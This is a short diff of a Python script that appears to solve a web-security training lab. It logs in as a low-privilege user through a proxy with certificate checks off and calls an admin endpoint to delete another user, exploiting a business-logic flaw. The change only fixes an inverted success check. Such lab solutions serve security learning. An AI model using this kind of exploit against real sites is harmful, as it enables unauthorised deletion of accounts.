@@ -18,7 +18,7 @@ def business_logic_flaw(s,url):
 	data={'csrf':csrf,'username':'wiener','password':'peter'}
 	r=s.post(url+'/login',allow_redirects=False,data=data,verify=False,proxies=proxies)
 	res=s.get(url+'/admin/delete?username=carlos',verify=False,proxies=proxies)
-	if "Congratulations" not in res.text:
+	if "Congratulations" in res.text:
 		print("[+] Successfully deleted user Carlos")
 	else:
 		print("[-] Not successful exploit")
